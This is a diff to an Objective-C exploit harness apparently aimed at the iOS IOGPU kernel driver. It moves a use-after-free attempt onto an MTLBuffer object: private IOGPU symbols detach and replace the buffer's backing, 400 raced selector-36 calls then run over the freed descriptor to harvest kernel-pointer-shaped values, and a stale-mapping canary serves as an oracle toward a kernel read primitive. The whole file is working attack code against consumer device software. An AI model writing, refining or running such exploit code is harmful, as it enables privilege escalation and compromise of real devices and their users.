@@ -25,6 +25,8 @@
 #import "LabLocalTime.h"
 
 #import <Foundation/Foundation.h>
+#import <Metal/Metal.h>
+#import <objc/message.h>
 #import <dlfcn.h>
 #import <fcntl.h>
 #import <mach/mach.h>
@@ -34,7 +36,7 @@
 #import <string.h>
 #import <unistd.h>
 
-#define P192_BUILD @"p192-reclaim-confusion-v1-selfarm"
+#define P192_BUILD @"p192-reclaim-confusion-v2-objectpath"
 
 typedef mach_port_t io_service_t;
 extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t *, mach_vm_size_t, int);
@@ -142,113 +144,113 @@ static void p192_guards(void) {
     }
     L([NSString stringWithFormat:@"fillers ok=%u/%u (their backing MDs now populate the zone)", fillOk, nFill]);
 
-    /* ---- S1b: the victim + canary page ---- */
-    L(@"--- S1b: victim + canary page ---");
+    /* ---- S1b: the victim = an MTLBuffer resource (the P009/P122 object
+       path — detach+replace PROVEN kr=0x0 on this device). The sel8
+       fillers stay as the zone pre-groom. ---- */
+    L(@"--- S1b: MTLBuffer victim (object path) + canary fill ---");
     SYNC();
-    uint32_t vid = 0; uint64_t vva = 0;
-    kern_return_t vkr = newRes(0x4000, &vid, &vva);
-    L([NSString stringWithFormat:@"victim sel8 kr=0x%x id=%u gpuVA=0x%llx", vkr, vid, (unsigned long long)vva]);
-    if (vkr != 0 || !vid) {
-        L(@"S1b failed — ladder ends clean (re-tap once before assuming a boot problem)");
-        if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
+    id<MTLDevice> mtl = MTLCreateSystemDefaultDevice();
+    if (!mtl) { L(@"STOP: no Metal device"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    id buf = [mtl newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
+    if (!buf) { L(@"STOP: buffer alloc failed"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    /* resourceRef (p122 law: unwrap Metal, then the selector) */
+    void *ref = NULL;
+    {
+        id unwrapped = buf;
+        SEL uw = NSSelectorFromString(@"unwrapMetal");
+        if ([unwrapped respondsToSelector:uw])
+            unwrapped = ((id(*)(id,SEL))objc_msgSend)(unwrapped, uw);
+        SEL rs = NSSelectorFromString(@"resourceRef");
+        if ([unwrapped respondsToSelector:rs])
+            ref = ((void *(*)(id,SEL))objc_msgSend)(unwrapped, rs);
     }
-    mach_vm_address_t page = 0;
-    kern_return_t kar = mach_vm_allocate(mach_task_self(), &page, 0x4000, VM_FLAGS_ANYWHERE);
-    if (kar != 0) { L(@"STOP: canary page alloc failed"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
-    volatile uint32_t *w = (volatile uint32_t *)page;
+    if (!ref) { L(@"STOP: no resourceRef"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    uint64_t (*getU64)(void *) = (uint64_t (*)(void *))dlsym(iogpu, "IOGPUResourceGetGPUVirtualAddressLength");
+    int (*getTy)(void *) = (int (*)(void *))dlsym(iogpu, "IOGPUResourceGetType");
+    uint32_t rid = *(uint32_t *)((uint8_t *)ref + 0x30);
+    mach_port_t rconn = 0;
+    { void *d2 = *(void **)((uint8_t *)ref + 0x10); if (d2) rconn = *(uint32_t *)((uint8_t *)d2 + 0x14); }
+    int ty = getTy ? getTy(ref) : -1;
+    uint64_t glen = getU64 ? getU64(ref) : 0x4000;
+    if (!glen) glen = 0x4000;
+    L([NSString stringWithFormat:@"victim ref=%p type=0x%x rid=0x%x conn=0x%x glen=%llu",
+       ref, ty, rid, rconn, (unsigned long long)glen]);
+    if (ty != 0x80) { L(@"STOP: expected type 0x80 (P009 law)"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    void *cpu = [buf contents];
+    if (!cpu) { L(@"STOP: contents NULL"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    volatile uint32_t *w = (volatile uint32_t *)cpu;
     for (int i = 0; i < 0x4000/4; i++) w[i] = 0xC0DEC0DEu ^ (uint32_t)i;
-    L([NSString stringWithFormat:@"canary page=0x%llx filled", (unsigned long long)page]);
+    L(@"canary fill through [buf contents] done");
 
-    /* ---- self-arm decision (kill switch reverts to the manual law) ---- */
-    BOOL noArm = [[NSFileManager defaultManager] fileExistsAtPath:
-        [docs stringByAppendingPathComponent:@"p192_noarm.txt"]];
-    if (noArm) {
-        L(@"kill switch present — armed ladder SKIPPED (manual p192_arm.txt law)");
-        NSString *arm = [docs stringByAppendingPathComponent:@"p192_arm.txt"];
-        if ([[NSFileManager defaultManager] fileExistsAtPath:arm]) {
-            [[NSFileManager defaultManager] removeItemAtPath:arm error:nil];
-            L(@"p192_arm.txt found and CONSUMED — running the armed ladder manually");
-            noArm = NO;
-        } else {
-            L(@"VERDICT: S1 recorded; arm (or remove the kill switch) to continue");
-            if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
-        }
+    /* symbols (object path — the device-proven detach/replace) */
+    int (*detachFn)(void *) = (int (*)(void *))dlsym(iogpu, "IOGPUResourceDetachBacking");
+    int (*replaceFn)(void *, void *, uint64_t) = (int (*)(void *, void *, uint64_t))dlsym(iogpu, "IOGPUResourceReplaceBackingWithBytes");
+    if (!detachFn || !replaceFn || !rconn) {
+        L(@"STOP: object-path symbols missing"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log;
     }
 
-    /* ---- S2 (self-armed): detach + replace ---- */
-    L(@"--- S2: sel37 detach -> sel38 replace (release-under-map) ---");
+    /* ---- S2 (self-armed): detach -> replaceBytes, SAME len (P009 law) ---- */
+    L(@"--- S2: detach -> replaceBytes (the release-under-map, object path) ---");
     SYNC();
-    kern_return_t krD = 0, krR = 0;
+    int dkr = 0, rkr = 0;
+    void *newpage = NULL;
     if (sigsetjmp(p192_jmp, 1) == 0) {
         p192_in = 1;
-        uint8_t inD[0x18]; memset(inD, 0, sizeof inD);
-        *(uint32_t *)(inD + 0) = vid;
-        uint64_t oD = 0; size_t oDs = 8;
-        krD = callStruct(conn, 37, inD, sizeof inD, &oD, &oDs);
-        uint8_t inR[0x18]; memset(inR, 0, sizeof inR);
-        *(uint32_t *)(inR + 0) = vid;
-        *(uint64_t *)(inR + 8) = page;
-        *(uint64_t *)(inR + 16) = 0x4000;
-        uint64_t oR = 0; size_t oRs = 8;
-        krR = callStruct(conn, 38, inR, sizeof inR, &oR, &oRs);
+        dkr = detachFn(ref);
+        if (dkr == 0) {
+            kern_return_t kar = mach_vm_allocate(mach_task_self(),
+                (mach_vm_address_t *)&newpage, (mach_vm_size_t)glen, VM_FLAGS_ANYWHERE);
+            if (kar == 0 && newpage) {
+                memset(newpage, 0xA5, (size_t)glen);   /* the P009 fill law */
+                rkr = replaceFn(ref, newpage, glen);
+            } else rkr = -2;
+        }
         p192_in = 0;
-    } else { p192_in = 0; krD = krR = -1; }
-    L([NSString stringWithFormat:@"detach kr=0x%x  replace kr=0x%x", krD, krR]);
+    } else { p192_in = 0; dkr = rkr = -1; }
+    L([NSString stringWithFormat:@"detach kr=0x%x  replace kr=0x%x (P009 law: 0x0 = MD1 freed)", dkr, rkr]);
 
     /* ---- S3 (same tap): the TRIGGER — raced sel36 over the freed MD ---- */
-    L(@"--- S3: raced sel36 reads over the freed descriptor ---");
+    L([NSString stringWithFormat:@"--- S3: raced sel36 reads (rid=0x%x on the resource conn) ---", rid]);
     SYNC();
-    uint32_t shaped = 0, refused = 0, total = 0;
+    uint32_t shaped = 0, refused = 0, ok36 = 0, total = 0;
     uint64_t shapedVals[8]; memset(shapedVals, 0, sizeof shapedVals);
     for (int t = 0; t < 400; t++) {
-        uint64_t in[3]; in[0] = vid; in[1] = (t % 16) * 0x100; in[2] = 0x40;
+        uint64_t in[3]; in[0] = rid; in[1] = (t % 16) * 0x100; in[2] = 0x40;
         uint64_t o1 = 0; size_t o1s = 8;
         kern_return_t kr = 0;
         if (sigsetjmp(p192_jmp, 1) == 0) {
             p192_in = 1;
-            kr = callScalar(conn, 36, in, 3, &o1, &o1s, NULL, NULL, NULL, NULL);
+            kr = callScalar(rconn, 36, in, 3, &o1, &o1s, NULL, NULL, NULL, NULL);
             p192_in = 0;
         } else { p192_in = 0; kr = -1; }
         total++;
         if (kr == 0) {
-            /* kernel-shaped = the 0xfffffe0007.. band (T8150 kernel image)
-               or a nonzero pointer-class value we did not write */
+            ok36++;
             if ((o1 >> 32) == 0xfffffe00 || (o1 >> 40) == 0xffffff) {
                 shaped++;
-                if (shaped <= 8) { shapedVals[shaped-1] = o1; }
+                if (shaped <= 8) shapedVals[shaped-1] = o1;
             }
-        } else if (kr != 0xe00002c2) { refused++; }
+        } else if (kr != 0xe00002c2) refused++;
     }
-    L([NSString stringWithFormat:@"sel36 races: total=%u shaped=%u refused=%u", total, shaped, refused]);
+    L([NSString stringWithFormat:@"sel36 races: total=%u ok=%u shaped=%u refused=%u",
+       total, ok36, shaped, refused]);
     for (int i = 0; i < 8 && shapedVals[i]; i++)
-        L([NSString stringWithFormat:@"  shaped[0x%llx]", (unsigned long long)shapedVals[i]]);
-    /* one second sel38 walk as the alternative trigger */
-    SYNC();
-    kern_return_t krW = 0;
-    if (sigsetjmp(p192_jmp, 1) == 0) {
-        p192_in = 1;
-        uint8_t inW[0x18]; memset(inW, 0, sizeof inW);
-        *(uint32_t *)(inW + 0) = vid;
-        *(uint64_t *)(inW + 8) = page;
-        *(uint64_t *)(inW + 16) = 0x4000;
-        uint64_t oW = 0; size_t oWs = 8;
-        krW = callStruct(conn, 38, inW, sizeof inW, &oW, &oWs);
-        p192_in = 0;
-    } else { p192_in = 0; krW = -1; }
-    L([NSString stringWithFormat:@"second sel38 walk kr=0x%x", krW]);
+        L([NSString stringWithFormat:@"  shaped 0x%llx", (unsigned long long)shapedVals[i]]);
 
-    /* ---- S4: the oracle — canary re-read (single guarded read; the
-       cross-core law lives in p191 v3 if this lane needs the full sweep) ---- */
+    /* ---- S4: the oracle — the STALE MAP is [buf contents] ---- */
     SYNC();
-    volatile uint32_t *r = (volatile uint32_t *)page;
-    uint32_t v0 = 0, vN = 0; BOOL ok = NO;
+    volatile uint32_t *r = (volatile uint32_t *)cpu;
+    uint32_t v0 = 0, vN = 0, vN2 = 0; BOOL ok = NO;
     if (sigsetjmp(p192_jmp, 1) == 0) {
-        p192_in = 1; v0 = r[0]; vN = r[0x4000/4 - 1]; p192_in = 0; ok = YES;
+        p192_in = 1; v0 = r[0]; vN = r[0x4000/4 - 1]; vN2 = r[0x100]; p192_in = 0; ok = YES;
     } else { p192_in = 0; }
-    if (ok)
-        L([NSString stringWithFormat:@"canary re-read: 0x%08x/0x%08x (expected 0xC0DEC0DE/0xC0DE0CDE - "
-           @"match = pages intact)", v0, vN]);
-    else L(@"canary re-read TRAPPED");
+    if (ok) {
+        BOOL intact = (v0 == 0xC0DEC0DEu && vN == (0xC0DEC0DEu ^ 0xFFF));
+        L([NSString stringWithFormat:@"canary re-read (stale map): 0x%08x/0x%08x/0x%08x — %@",
+           v0, vN2, vN, intact ? @"INTACT (no free visible CPU-side; the descriptor-layer"
+           @" UAF is the remaining theory — see S3)" : @"CHANGED — foreign content in the stale map"]);
+        if (!intact) L(@"*** STALE-MAP CONTENT CHANGE = the descriptor-confusion receipt ***");
+    } else L(@"canary re-read TRAPPED (the map died with the backing)");
 
     /* ---- verdict ---- */
     L(@"");
@@ -257,7 +259,7 @@ static void p192_guards(void) {
         L([NSString stringWithFormat:@"descriptor-confusion RECEIPT: %u kernel-shaped sel36 replies "
            @"over the freed MD (band-class values above). This is occupancy-class "
            @"evidence — NOT hasKread (the gate stays kread32(kbase)==0xfeedfacf).", shaped]);
-    else if (krW == 0 || krR == 0)
+    else if (rkr == 0)
         L(@"the replace/detach executed with no kernel-shaped sel36 reply — "
           @"climb the filler count (p192_fillers.txt) and re-tap");
     else
